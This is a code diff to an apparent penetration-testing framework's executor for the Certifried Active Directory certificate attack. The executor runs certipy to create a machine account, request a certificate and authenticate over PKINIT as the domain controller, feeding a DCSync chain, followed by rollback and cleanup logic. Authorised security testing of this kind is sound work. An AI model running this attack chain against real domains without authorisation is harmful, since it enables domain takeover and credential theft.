@@ -30,17 +30,18 @@ the pfx immediately; as a composable FRONT by C it DEFERS to chain teardown (so
 it does not destroy the ``.ccache``/``dc_tgt`` a downstream DCSync consumes). C
 honours ``composable_rollback_defers``; N1 only declares it.
 
-``verified_recipe=False`` (recipe-known, not lab-proven). The created-account
+``verified_recipe=True`` after owned-lab low-privilege CLI and composed
+CERTIFRIED→DCSYNC proofs with a separate stored cleanup identity and an
+independent scorer. The created-account
 password / issued pfx / recovered NT hash / operator password are SECRETS: local
-vars / masked argv only, never in the receipt. UNVERIFIED (pin in-lab): the
-certipy account-create/req/auth/delete markers, the issued-pfx path, and the
-``nxc ldap`` read-back bind-OK marker.
+vars / masked argv only, never in the receipt.
 """
 from __future__ import annotations
 from .. import netresolve
 
 import re
 import secrets
+from dataclasses import replace
 from pathlib import Path
 from typing import Any, Optional
 
@@ -55,7 +56,7 @@ from .base import (SecretReveal, ValidationExecutor, ExecutorContext, StepRecord
 from .coercion import machine_account, _short_name
 
 
-# ---- UNVERIFIED certipy / nxc output markers (see module docstring) -----------
+# ---- certipy / nxc output markers pinned to owned-lab CLI output --------------
 _RE_ACCOUNT_CREATED = re.compile(
     r"(Successfully created account|Successfully added (machine|computer) account|"
     r"account created)", re.I)
@@ -66,11 +67,11 @@ _RE_REQ_ISSUED = re.compile(
     r"(Saved certificate and private key|Successfully requested certificate|"
     r"Got certificate with UPN)", re.I)
 _RE_PFX_PATH = re.compile(
-    r"Saved certificate and private key to ['\"]?([^'\"\s]+\.pfx)", re.I)
+    r"Sav(?:ed|ing) certificate and private key to ['\"]?([^'\"\s]+\.pfx)", re.I)
 _RE_AUTH_PRINCIPAL = re.compile(
     r"(?im)^\s*\[[*+]\]\s+Got hash for\s+['\"]?(?P<principal>[^'\":\s]+)")
 _RE_CCACHE = re.compile(
-    r"Saved credential cache to ['\"]?([^'\"\s]+\.ccache)", re.I)
+    r"Sav(?:ed|ing) credential cache to ['\"]?([^'\"\s]+\.ccache)", re.I)
 # nxc ldap bound/authenticated successfully (the read-back actually RAN). A
 # transport-failed read lacks this, so an "absent" result is never vacuous.
 _RE_LDAP_BIND_OK = re.compile(r"\bLDAP\b.*\[\+\]", re.I)
@@ -87,7 +88,7 @@ class CertifriedExecutor(ValidationExecutor):
     technique_class = "adcs"
     terminal_kind = "cert_issued_and_used"
     mutating = True
-    verified_recipe = False
+    verified_recipe = True
     # Capability-state metadata (toward C): a front from operator creds to a
     # DC-context TGT (PKINIT with the issued machine cert).
     pre = frozenset({states.S0_USER_CREDS})
@@ -98,7 +99,7 @@ class CertifriedExecutor(ValidationExecutor):
                   "<dc_fqdn> (MAQ>0) ; certipy req -template Machine -ca <ca> "
                   "-target <ca_host> ; certipy auth -pfx (PKINIT as DC) ; ROLLBACK "
                   "delete computer + positive LDAP read-back + destroy pfx "
-                  "(recipe-known, NOT lab-proven)")
+                  "(owned-lab CLI + composed chain proved)")
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
@@ -252,7 +253,7 @@ class CertifriedExecutor(ValidationExecutor):
                note="cert issued" if issued_ok else "request failed")
         if not issued_ok:
             errors.append("cert_request_failed")
-            self._rollback(ctx, cfg, new, dc_fqdn, op_auth, mutation, steps, errors, pfx, None, record)
+            self._rollback(ctx, cfg, new, dc_fqdn, mutation, steps, errors, pfx, None, record)
             return finish_artifact(steps, gate, mutation, None, False, errors)
 
         # 3) PKINIT with the issued pfx -> authenticate AS the DC -------------
@@ -306,7 +307,7 @@ class CertifriedExecutor(ValidationExecutor):
             return artifact
 
         # Standalone: delete + verify + destroy pfx immediately.
-        self._rollback(ctx, cfg, new, dc_fqdn, op_auth, mutation, steps, errors, pfx, ccache, record)
+        self._rollback(ctx, cfg, new, dc_fqdn, mutation, steps, errors, pfx, ccache, record)
         if mutation["applied"]:
             errors.append(f"advisory:rotate_credentials:{impersonated}@{cfg.domain}")
         complete = bool(issued_ok and auth_ok and mutation["rollback"]["verified"])
@@ -344,7 +345,6 @@ class CertifriedExecutor(ValidationExecutor):
             return {"performed": False, "verified": True, "method": None,
                     "note": "nothing to tear down"}
         cfg = ctx.config
-        op_auth = self._op_auth_argv(cfg)
         mutation = {"applied": True,
                     "rollback": {"performed": False, "method": None, "verified": False}}
         steps: list[StepRecord] = []
@@ -354,7 +354,7 @@ class CertifriedExecutor(ValidationExecutor):
             steps.append(StepRecord(name=name, ok=ok, argv_display=redact_argv(argv),
                                     returncode=res.returncode if res else None, note=note))
 
-        self._rollback(ctx, cfg, new, o.get("dc_fqdn") or "", op_auth, mutation,
+        self._rollback(ctx, cfg, new, o.get("dc_fqdn") or "", mutation,
                        steps, errors, o.get("pfx"), o.get("ccache"), record,
                        key_paths=key_material_paths(o),
                        certificate_possible=o.get("certificate_possible", False))
@@ -365,7 +365,20 @@ class CertifriedExecutor(ValidationExecutor):
                          else "computer deleted + pfx destroyed (read-back confirmed)")}
 
     # ---------------------------------------------------------------- rollback
-    def _rollback(self, ctx, cfg, new, dc_fqdn, op_auth, mutation, steps, errors,
+    @staticmethod
+    def _cleanup_config(cfg, errors):
+        """Use an optional stored cleanup identity only for delete/read-back."""
+        if not cfg.cleanup_username:
+            return cfg
+        if (not cfg.cleanup_domain or cfg.cleanup_domain.casefold() != cfg.domain.casefold()
+                or not any((cfg.cleanup_password, cfg.cleanup_nt_hash, cfg.cleanup_aes_key))):
+            errors.append("cleanup_credential_scope_invalid")
+            return cfg
+        return replace(cfg, username=cfg.cleanup_username,
+                       password=cfg.cleanup_password, nt_hash=cfg.cleanup_nt_hash,
+                       aes_key=cfg.cleanup_aes_key)
+
+    def _rollback(self, ctx, cfg, new, dc_fqdn, mutation, steps, errors,
                   pfx, ccache, record, *, key_paths=(), certificate_possible=False) -> None:
         """Delete the created computer, verify via a POSITIVE LDAP read-back (the
         bind succeeded AND the computer is absent -- never a vacuous empty query),
@@ -381,7 +394,10 @@ class CertifriedExecutor(ValidationExecutor):
             "certipy account delete ; LDAP read-back (bind-ok AND computer absent) ; "
             "destroy issued pfx")
 
-        del_argv = ["certipy-ad", "account", "delete", *op_auth, "-dc-ip", dc, "-user", new]
+        cleanup_cfg = self._cleanup_config(cfg, errors)
+        cleanup_auth = self._op_auth_argv(cleanup_cfg)
+
+        del_argv = ["certipy-ad", "account", "delete", *cleanup_auth, "-dc-ip", dc, "-user", new]
         # Certipy 5 asks for confirmation on stdin and otherwise exits after
         # EOF without deleting the object, sometimes with return code zero.
         res = ctx.runner.run(del_argv, timeout=cfg.tool_timeout_s, input_data="y\n")
@@ -394,7 +410,7 @@ class CertifriedExecutor(ValidationExecutor):
         dc_short = _short_name(dc_fqdn)
         read_filter = (f"(|(sAMAccountName={new}$)(sAMAccountName={dc_short}$))"
                        if dc_short else f"(sAMAccountName={new}$)")
-        read_argv = ["nxc", "ldap", dc, *self._nxc_auth(cfg), "--query", read_filter,
+        read_argv = ["nxc", "ldap", dc, *self._nxc_auth(cleanup_cfg), "--query", read_filter,
                      "sAMAccountName"]
         res = ctx.runner.run(read_argv, timeout=cfg.tool_timeout_s)
         read_out = res.stdout or ""
